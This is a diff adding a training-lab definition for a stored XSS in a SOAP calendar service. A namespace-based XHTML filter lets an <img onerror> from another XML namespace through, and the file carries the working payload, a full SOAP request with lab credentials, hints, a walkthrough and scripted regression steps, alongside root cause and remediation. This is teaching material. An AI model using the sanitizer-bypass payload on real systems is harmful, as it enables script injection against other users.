@@ -1,0 +1,164 @@
+id: soap-namespace-confusion
+order: 47
+title: Namespace confusion between the XML sanitizer and the page
+category: soap-api
+technique: mutation
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/CalendarSync
+  docs: /soap/CalendarSync?wsdl
+difficulty: advanced
+summary: Event agendas arrive as XHTML inside the SOAP request; the service filters the XHTML and stores the result as HTML.
+description: |
+  A CalendarSync event can carry an agenda in `Description`, written as XHTML. The service walks the XML,
+  keeps the allowed XHTML elements, drops the rest and stores the result as HTML, which the **Calendar** shows
+  under the event. The room panels add elements of their own to descriptions.
+
+  Make script run when **Priya Shah** opens the Calendar.
+application:
+  feature: Calendar — event agendas (XHTML from CalendarSync)
+  route: /calendar
+  method: POST /soap/CalendarSync PublishEvent (store) → GET /calendar (render)
+vulnerable_input:
+  source: SOAP request body, PublishEvent/Event/Description (XML elements)
+  name: Description
+output_context: HTML (an XML tree re-serialised as HTML; namespaces are lost)
+sink: descriptionToHtml() in soap/xhtml.js → calendar_events.description_html → <%- %> in views/calendar.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-436
+      name: Interpretation Conflict
+learning_objectives:
+  - Understand XML namespaces (default namespace declarations, qualified names) and how a filter can depend on them.
+  - See how serialising XML as HTML changes meaning - the browser parses the markup, not the namespaces.
+  - Understand why sanitising must happen on the final HTML, in the context where it is used.
+prerequisites:
+  - Completed "Mutation XSS from a server/browser HTML parser differential".
+  - Completed "Stored XSS in a calendar event published over SOAP".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /calendar.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/calendar$
+  victim_steps:
+    - login: victim
+    - goto: /calendar
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-namespace-confusion). Published events are removed.
+  control_api: 'POST /control/activate {"labId": "soap-namespace-confusion", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/soap/xhtml.js
+    - services/app/src/routes/calendar.js
+  region: lab:soap-namespace-confusion
+  vulnerable: The filter checks only elements in the XHTML namespace and copies elements of other namespaces through with their attributes; serialised as HTML they lose the namespace. The page prints the stored HTML as it is.
+  secure: Elements in other namespaces are dropped, the resulting HTML is sanitised with the rich-text policy, and the page sanitises again at output.
+  secure_reference: services/app/src/soap/xhtml.js and services/app/src/routes/calendar.js (#region lab:soap-namespace-confusion, secure branches)
+  data_flow:
+    - 'Source: POST /soap/CalendarSync, Event/Description with <img xmlns="urn:x-room-panel:ext" onerror="…"/>'
+    - 'Filter (namespace-based): XHTML elements are checked; the urn:x-room-panel:ext element is copied with its attributes'
+    - 'Mutation: serialised as HTML → <img src="x" onerror="alert(document.domain)">'
+    - 'Sink: <div class="event-description small"><%- e.descriptionHtml %></div> on /calendar'
+  root_cause: >-
+    The sanitizer judged elements by namespace in the XML, but the output is HTML, where an <img> is an <img>
+    whatever namespace it had. The check and the use disagreed about what the markup means.
+  remediation: >-
+    Sanitise the final HTML with an allowlist sanitizer in its HTML context (and again at output); drop anything
+    you do not understand rather than passing it through.
+hints:
+  - Send a description with <p xmlns="http://www.w3.org/1999/xhtml"> and an <img onerror> in the same namespace. What is kept?
+  - Which elements does the filter check? What does it do with an element in another namespace?
+  - When the result is HTML, what does the browser make of <img xmlns="urn:something" …>?
+solution:
+  payload: '<img xmlns="urn:x-room-panel:ext" src="x" onerror="alert(document.domain)"/>'
+  walkthrough: |
+    1. An XHTML `<img onerror>` in the description is removed: XHTML elements are checked against an allowlist.
+    2. Put the image in another namespace, next to some XHTML:
+       ```http
+       POST /soap/CalendarSync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+             <Event>
+               <Uid>room-panel-2.14-1100</Uid>
+               <Subject>Room 2.14 handover</Subject>
+               <StartsAt>2026-12-17T11:00:00Z</StartsAt>
+               <EndsAt>2026-12-17T11:30:00Z</EndsAt>
+               <Description>
+                 <p xmlns="http://www.w3.org/1999/xhtml">Agenda: keys and <strong>projector</strong>.</p>
+                 <img xmlns="urn:x-room-panel:ext" src="x" onerror="alert(document.domain)"/>
+               </Description>
+             </Event>
+           </PublishEvent>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/CalendarSync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. The stored description is `<p>Agenda: keys and <strong>projector</strong>.</p><img src="x" onerror="alert(document.domain)">`.
+       Open the **Calendar**: the alert fires.
+    4. Run the victim simulation: Priya opens the Calendar.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/CalendarSync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+                <Event>
+                  <Uid>room-panel-2.14-1100</Uid>
+                  <Subject>Room 2.14 handover</Subject>
+                  <StartsAt>2026-12-17T11:00:00Z</StartsAt>
+                  <EndsAt>2026-12-17T11:30:00Z</EndsAt>
+                  <Description>
+                    <p xmlns="http://www.w3.org/1999/xhtml">Agenda: keys and <strong>projector</strong>.</p>
+                    <img xmlns="urn:x-room-panel:ext" src="x" onerror="alert(document.domain)"/>
+                  </Description>
+                </Event>
+              </PublishEvent>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
